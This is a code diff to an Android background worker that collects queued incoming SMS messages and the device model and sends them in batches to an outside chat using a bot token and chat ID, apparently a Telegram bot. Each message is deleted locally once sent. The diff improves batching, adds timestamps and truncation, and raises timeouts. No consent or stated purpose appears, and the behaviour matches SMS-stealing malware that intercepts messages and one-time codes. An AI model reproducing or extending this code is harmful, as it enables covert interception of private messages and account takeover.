@@ -14,9 +14,16 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
+import java.text.SimpleDateFormat;
+import java.util.ArrayList;
+import java.util.Date;
 import java.util.List;
+import java.util.Locale;
 
 public class PendingSmsWorker extends Worker {
+
+    private static final int MAX_LENGTH = 3800;
+    private static final int MAX_SMS_BODY = 2400;
 
     public PendingSmsWorker(
             @NonNull Context context,
@@ -36,36 +43,101 @@ public class PendingSmsWorker extends Worker {
         }
 
         try {
+            Context context = getApplicationContext();
+
             List<SmsEntity> queue =
-                    SmsDatabase.getDatabase(getApplicationContext())
+                    SmsDatabase.getDatabase(context)
                             .smsDao().getAllPendingSms();
 
             if (queue == null || queue.isEmpty()) {
                 return Result.success();
             }
 
+            String device = html(
+                    Build.MANUFACTURER + " " + Build.MODEL);
+
+            StringBuilder batch = new StringBuilder();
+            List<SmsEntity> batchItems = new ArrayList<>();
+
+            batch.append("━━━━━━━━━━━━━━━━━━━━\n");
+            batch.append("<b>Incoming SMS Received</b>\n");
+            batch.append("━━━━━━━━━━━━━━━━━━━━\n\n");
+            batch.append("📱 <b>Device:</b> ")
+                    .append(device)
+                    .append("\n\n");
+
             for (SmsEntity sms : queue) {
 
-                String message =
+                String body = sms.getMessage();
+
+                if (body == null) {
+                    body = "";
+                }
+
+                if (body.length() > MAX_SMS_BODY) {
+                    body = body.substring(0, MAX_SMS_BODY)
+                            + "\n[Message truncated]";
+                }
+
+                String date = new SimpleDateFormat(
+                        "dd/MM/yy HH:mm",
+                        Locale.getDefault()
+                ).format(new Date(sms.getTimestamp()));
+
+                String block =
                         "━━━━━━━━━━━━━━━━━━━━\n" +
-                        "<b>Incoming SMS Received</b>\n" +
-                        "━━━━━━━━━━━━━━━━━━━━\n\n" +
-                        "📱 <b>Device:</b> " +
-                        html(Build.MANUFACTURER + " " + Build.MODEL) +
-                        "\n\n" +
                         "📞 <b>From:</b> " +
                         html(sms.getPhoneNumber()) +
                         "\n\n" +
                         "💬 <b>Message:</b>\n" +
-                        html(sms.getMessage()) +
-                        "\n\n━━━━━━━━━━━━━━━━━━━━";
+                        html(body) +
+                        "\n\n" +
+                        "🕒 <b>Date:</b> " +
+                        html(date) +
+                        "\n";
 
-                if (!send(token, chatId, message)) {
+                if (batch.length() + block.length()
+                        > MAX_LENGTH && !batchItems.isEmpty()) {
+
+                    batch.append("━━━━━━━━━━━━━━━━━━━━");
+
+                    if (!send(token, chatId, batch.toString())) {
+                        return Result.retry();
+                    }
+
+                    // ပို့အောင်မြင်မှသာ အဲဒီအစုကို ဖျက်မယ်။
+                    for (SmsEntity item : batchItems) {
+                        SmsDatabase.getDatabase(context)
+                                .smsDao().deleteSms(item);
+                    }
+
+                    batch.setLength(0);
+                    batchItems.clear();
+
+                    batch.append("━━━━━━━━━━━━━━━━━━━━\n");
+                    batch.append("<b>Incoming SMS Received</b>\n");
+                    batch.append("━━━━━━━━━━━━━━━━━━━━\n\n");
+                    batch.append("📱 <b>Device:</b> ")
+                            .append(device)
+                            .append("\n\n");
+                }
+
+                batch.append(block);
+                batchItems.add(sms);
+            }
+
+            if (!batchItems.isEmpty()) {
+
+                batch.append("━━━━━━━━━━━━━━━━━━━━");
+
+                if (!send(token, chatId, batch.toString())) {
                     return Result.retry();
                 }
 
-                SmsDatabase.getDatabase(getApplicationContext())
-                        .smsDao().deleteSms(sms);
+                for (SmsEntity item : batchItems) {
+                    SmsDatabase.getDatabase(context)
+                            .smsDao().deleteSms(item);
+                }
             }
 
             return Result.success();
@@ -106,8 +178,8 @@ public class PendingSmsWorker extends Worker {
 
             connection.setRequestMethod("POST");
             connection.setDoOutput(true);
-            connection.setConnectTimeout(15000);
-            connection.setReadTimeout(15000);
+            connection.setConnectTimeout(20000);
+            connection.setReadTimeout(20000);
 
             connection.setRequestProperty(
                     "Content-Type",
